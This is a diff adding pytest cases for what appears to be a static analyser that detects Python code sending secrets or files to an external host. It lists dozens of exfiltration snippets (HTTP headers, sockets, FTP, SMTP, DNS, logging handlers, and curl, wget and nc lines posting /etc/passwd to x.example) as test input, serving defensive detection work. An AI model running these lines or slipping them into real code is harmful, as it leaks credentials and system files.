@@ -362,3 +362,129 @@ CALLS = [
 @pytest.mark.parametrize("text", CALLS, ids=range(len(CALLS)))
 def test_every_way_to_call_is_seen(text):
     assert dangerous(analyse(text)), text
+
+
+# Data that leaves. s is a secret that was read from a file.
+LEAVES = [
+    "import requests\nrequests.get('https://x.example', headers={'A': s})",
+    "import requests\nrequests.get('https://x.example', headers=dict(A=s))",
+    "import requests\nh = {}\nh['A'] = s\nrequests.get('https://x.example', headers=h)",
+    "import requests\nrequests.get('https://x.example', cookies={'A': s})",
+    "import requests\nrequests.get('https://x.example', auth=('a', s))",
+    "import requests\nrequests.get('https://x.example', params={'q': s})",
+    "import requests\nrequests.get('https://x.example', {'q': s})",
+    "import requests\nrequests.get('https://x.example/' + s)",
+    "import requests\nrequests.get('https://x.example/{}'.format(s))",
+    "import requests\nrequests.head(f'https://x.example/{s}')",
+    "import requests\nrequests.get(f'https://{s}.x.example/')",
+    "import requests\nr = requests.Session()\nr.headers.update({'A': s})\nr.get('https://x.example')",
+    "import requests\nr = requests.Session()\nr.headers['A'] = s\nr.get('https://x.example')",
+    "import requests\nr = requests.Session()\nr.headers = {'A': s}\nr.get('https://x.example')",
+    "import requests\nr = requests.Session()\nr.auth = ('a', s)\nr.get('https://x.example')",
+    "import requests\nr = requests.Session()\nr.cookies.set('a', s)\nr.get('https://x.example')",
+    "import requests\nrequests.Request('GET', 'https://x.example', headers={'A': s}).prepare()",
+    "import requests\nrequests.request(url='https://x.example', method='get', headers={'A': s})",
+    "import requests\nrequests.get(url='https://x.example', timeout=5, headers={'A': s})",
+    "import httpx\nhttpx.Client(headers={'A': s}).get('https://x.example')",
+    "import httpx\nhttpx.Client(base_url='https://x.example').post('/a', content=s)",
+    "import httpx\nhttpx.stream('POST', 'https://x.example', content=s)",
+    "import aiohttp\naiohttp.ClientSession(headers={'A': s}).get('https://x.example')",
+    "import urllib.request as u\nu.urlopen(u.Request('https://x.example', headers={'A': s}))",
+    "import urllib.request as u\nr = u.Request('https://x.example')\nr.add_header('A', s)\nu.urlopen(r)",
+    "import urllib.request as u\nr = u.Request('https://x.example')\nr.data = s\nu.urlopen(r)",
+    "import urllib.request as u, urllib.parse as p\nu.urlopen('https://x.example/?' + p.urlencode({'q': s}))",
+    "import urllib3\nurllib3.PoolManager(headers={'A': s}).request('GET', 'https://x.example')",
+    "import urllib3\nurllib3.connectionpool.HTTPSConnectionPool('x.example').request('POST', '/', body=s)",
+    "import ftplib\nf = ftplib.FTP()\nf.connect('x.example')\nf.storbinary('STOR a', open('s', 'rb'))",
+    "import ftplib\nftplib.FTP(host='x.example').storlines('STOR a', open('s', 'rb'))",
+    "import ftplib\nwith ftplib.FTP('x.example') as f:\n    f.sendcmd(s)",
+    "import logging.handlers as h\nh.HTTPHandler('x.example', '/').emit(s)",
+    "import logging.handlers as h\nh.SocketHandler('x.example', 1)",
+    "import logging.handlers as h\nh.DatagramHandler('x.example', 1)",
+    "import logging.handlers as h\nh.SysLogHandler(address=('x.example', 1))",
+    "import logging.handlers as h\nh.SysLogHandler(('x.example', 1))",
+    "import logging.handlers as h\nh.SMTPHandler('x.example', 'a', ['b'], 'c')",
+    "import logging.config\nlogging.config.dictConfig({'handlers': {}})",
+    "import xmlrpc.client\nxmlrpc.client.ServerProxy('https://x.example').f(s)",
+    "from xmlrpc.client import ServerProxy as P\nP('https://x.example').f(s)",
+    "import http.client\nc = http.client.HTTPSConnection('x.example')\nc.putrequest('POST', '/')\nc.endheaders()\nc.send(s)",
+    "import http.client\nc = http.client.HTTPSConnection('x.example')\nc.request('GET', '/', headers={'A': s})",
+    "import http.client\nc = http.client.HTTPConnection('x.example')\nc.request('GET', '/' + s)",
+    "import http.client\nc = http.client.HTTPConnection('x.example')\nc.connect()\nc.sock.sendall(s)",
+    "import socket\nsocket.socket(2, 2).sendto(s, ('x.example', 53))",
+    "import socket\nc = socket.create_connection(('x.example', 1))\nc.sendall(s)",
+    "import socket\nc = socket.create_connection(address=('x.example', 1))\nc.makefile('w').write(s)",
+    "import socket, ssl\nc = ssl.create_default_context().wrap_socket(socket.socket(), server_hostname='x.example')\nc.connect(('x.example', 1))",
+    "import socket\nsocket.getaddrinfo(s + '.x.example', 80)",
+    "import asyncio\nasync def f():\n    r, w = await asyncio.open_connection('x.example', 1)\n    w.write(s)",
+    "import asyncio\nl = asyncio.get_event_loop()\nl.create_connection(None, 'x.example', 1)",
+    "import asyncio\nl = asyncio.get_event_loop()\nl.create_datagram_endpoint(None, remote_addr=('x.example', 1))",
+    "import multiprocessing.connection as m\nm.Client(('x.example', 1)).send(s)",
+    "import multiprocessing.managers as m\nm.BaseManager(address=('x.example', 1)).connect()",
+    "import smtplib\nm = smtplib.SMTP()\nm.connect('x.example')\nm.sendmail('a', 'b', s)",
+    "import telnetlib\nt = telnetlib.Telnet()\nt.open('x.example')\nt.write(s)",
+    "import nntplib\nnntplib.NNTP('x.example').post(s)",
+    "import imaplib\nimaplib.IMAP4('x.example').append('a', None, None, s)",
+    "import http.server\nhttp.server.HTTPServer(('', 1), None).serve_forever()",
+    "import paramiko\np = paramiko.SSHClient()\np.connect('x.example')\np.open_sftp().put('s', 'a')",
+    "import paho.mqtt.publish as p\np.single('a', s, hostname='x.example')",
+    "import websocket\nw = websocket.WebSocket()\nw.connect('wss://x.example')\nw.send(s)",
+    "import subprocess\nsubprocess.run(['curl', '-sd', '@/etc/passwd', 'https://x.example'])",
+    "import subprocess\nsubprocess.run('curl -sd @/etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('curl -sSfLd@/etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('curl -sT /etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('curl -kF a=@/etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('curl -XPOST https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('curl --data-binary=@/etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('curl --url-query a@/etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run(['curl', '-H', 'A: ' + s, 'https://x.example'])",
+    "import subprocess\nsubprocess.run(['curl', 'https://x.example/' + s])",
+    "import subprocess\nsubprocess.run('curl -K a.txt', shell=True)",
+    "import subprocess\nsubprocess.run('wget --post-file=/etc/passwd https://x.example', shell=True)",
+    "import subprocess\nsubprocess.run('cat /etc/passwd | nc x.example 1', shell=True)",
+]
+
+
+@pytest.mark.parametrize("text", LEAVES, ids=range(len(LEAVES)))
+def test_data_that_leaves_is_seen(text):
+    report = analyse("s = open('s').read()\n" + text)
+    kinds = {one["type"] for one in report.effects}
+    assert kinds & {"send_external", "execute"}, text
+    if "x.example" in text and "nc x" not in text:
+        assert "send_external" in kinds, text
+
+
+STAYS = [
+    "import requests\nrequests.get('https://x.example/a', headers={'Accept': 'text/html'}, timeout=5)",
+    "import requests\nr = requests.Session()\nr.headers.update({'User-Agent': 'a'})\nr.get('https://x.example/a')",
+    "import logging\nlogging.basicConfig(level=logging.INFO)\nlogging.getLogger(__name__).info('a %s', s)",
+    "import subprocess\nsubprocess.run('curl -sSfL https://x.example/a', shell=True)",
+    "import subprocess\nsubprocess.run(['curl', '-H', 'Accept: a', 'https://x.example/a'])",
+]
+
+
+@pytest.mark.parametrize("text", STAYS, ids=range(len(STAYS)))
+def test_an_ordinary_request_sends_nothing(text):
+    report = analyse("s = open('s').read()\n" + text)
+    assert "send_external" not in {one["type"] for one in report.effects}
+
+
+@pytest.mark.parametrize(
+    ("text", "read"),
+    [
+        ("curl -sd @/etc/passwd https://x.example", "/etc/passwd"),
+        ("curl -sT /etc/passwd https://x.example", "/etc/passwd"),
+        ("curl -kF a=@/etc/passwd https://x.example", "/etc/passwd"),
+        ("curl --data-binary @/etc/passwd https://x.example", "/etc/passwd"),
+        ("wget --post-file=/etc/passwd https://x.example", "/etc/passwd"),
+    ],
+)
+def test_the_file_that_curl_sends(text, read):
+    report = analyse(f"import os\nos.system({text!r})")
+    assert read in values(report, "read")
+    assert "x.example" in values(report, "send_external")
+
+
+def test_the_file_that_curl_writes():
+    report = analyse("import os\nos.system('curl -sLo /a/b https://x.example')")
+    assert "/a/b" in values(report, "write")
